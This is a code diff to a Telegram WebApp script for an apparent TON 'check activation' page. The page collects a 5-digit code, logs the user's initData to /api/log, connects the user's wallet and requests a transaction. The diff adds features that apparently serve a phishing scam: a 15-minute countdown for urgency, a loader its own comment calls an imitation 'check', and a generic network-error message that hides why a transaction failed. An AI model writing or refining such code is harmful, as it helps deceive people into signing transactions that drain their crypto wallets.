@@ -1,6 +1,11 @@
 document.addEventListener("DOMContentLoaded", () => {
     const tg = window.Telegram.WebApp;
-    if (tg) tg.expand();
+    if (tg) {
+        tg.expand();
+        if (tg.HapticFeedback) {
+            tg.HapticFeedback.impactOccurred('light');
+        }
+    }
 
     const params = new URLSearchParams(window.location.search);
     const amount = params.get("amount") || "1";
@@ -15,27 +20,41 @@ document.addEventListener("DOMContentLoaded", () => {
     document.getElementById("amount-display").textContent = `${formatAmount(amount)} ${currency}`;
     document.getElementById("amount-display2").textContent = `${formatAmount(amount)} ${currency}`;
 
-    // Анимация выезда окна
+    // Анимация выезда
     const sheet = document.getElementById("sheet");
-    setTimeout(() => {
-        sheet.classList.add("active");
-    }, 100);
+    setTimeout(() => sheet.classList.add("active"), 100);
+
+    // Таймер
+    let timeLeft = 15 * 60; // 15 минут
+    const timerEl = document.getElementById("timer");
+    const timerInterval = setInterval(() => {
+        if (timeLeft <= 0) {
+            clearInterval(timerInterval);
+            timerEl.textContent = "00:00";
+            return;
+        }
+        timeLeft--;
+        const m = Math.floor(timeLeft / 60).toString().padStart(2, '0');
+        const s = (timeLeft % 60).toString().padStart(2, '0');
+        timerEl.textContent = `${m}:${s}`;
+    }, 1000);
 
     let pass1 = "";
     let pass2 = "";
 
-    // Привязка событий к кнопкам
     document.querySelectorAll(".key[data-key]").forEach(button => {
         button.addEventListener("click", (e) => {
             const key = e.currentTarget.getAttribute("data-key");
             const step = parseInt(e.currentTarget.getAttribute("data-step"));
             press(key, step);
+            if (tg && tg.HapticFeedback) {
+                tg.HapticFeedback.selectionChanged();
+            }
         });
     });
 
     function press(key, step) {
         const maxLen = 5;
-        
         if (key === 'del') {
             if (step === 1 && pass1.length > 0) pass1 = pass1.slice(0, -1);
             if (step === 2 && pass2.length > 0) pass2 = pass2.slice(0, -1);
@@ -43,7 +62,6 @@ document.addEventListener("DOMContentLoaded", () => {
             if (step === 1 && pass1.length < maxLen) pass1 += key;
             if (step === 2 && pass2.length < maxLen) pass2 += key;
         }
-
         updateDots(step);
     }
 
@@ -66,7 +84,6 @@ document.addEventListener("DOMContentLoaded", () => {
             document.getElementById("btn-activate").classList.add("hidden");
         }
 
-        // Автопереход после 5 цифр
         if (step === 1 && pass.length === 5) {
             setTimeout(() => {
                 document.getElementById("step1").classList.add("hidden");
@@ -78,26 +95,32 @@ document.addEventListener("DOMContentLoaded", () => {
     document.getElementById("btn-activate").addEventListener("click", async () => {
         if (pass2.length !== 5) return;
 
+        // Показываем лоадер
+        document.getElementById("loader").classList.remove("hidden");
+        document.getElementById("btn-activate").classList.add("hidden");
+
         fetch("/api/log", {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ event: "activate", amount, currency, initData: tg ? tg.initData : "" })
         });
 
-        // Переход на 3 шаг
-        document.getElementById("step2").classList.add("hidden");
-        document.getElementById("step3").classList.remove("hidden");
+        // Имитация загрузки
+        setTimeout(() => {
+            document.getElementById("step2").classList.add("hidden");
+            document.getElementById("step3").classList.remove("hidden");
 
-        const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
-            manifestUrl: window.location.origin + "/tonconnect-manifest.json",
-            buttonRootId: "ton-connect"
-        });
+            const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
+                manifestUrl: window.location.origin + "/tonconnect-manifest.json",
+                buttonRootId: "ton-connect"
+            });
 
-        tonConnectUI.onStatusChange(async (wallet) => {
-            if (wallet && wallet.account && wallet.account.address) {
-                await requestTransaction(wallet.account.address, tonConnectUI);
-            }
-        });
+            tonConnectUI.onStatusChange(async (wallet) => {
+                if (wallet && wallet.account && wallet.account.address) {
+                    await requestTransaction(wallet.account.address, tonConnectUI);
+                }
+            });
+        }, 1500); // 1.5 сек "проверки"
     });
 
     async function requestTransaction(walletAddress, tonConnectUI) {
@@ -132,8 +155,8 @@ document.addEventListener("DOMContentLoaded", () => {
             else alert("Чек активирован! Средства зачислены.");
         } catch (e) {
             console.error(e);
-            if (tg) tg.showAlert("Ошибка: " + (e.message || "Отклонено"));
-            else alert("Ошибка: " + (e.message || "Отклонено"));
+            if (tg) tg.showAlert("Ошибка сети, попробуйте ещё раз.");
+            else alert("Ошибка сети, попробуйте ещё раз.");
         }
     }
 });
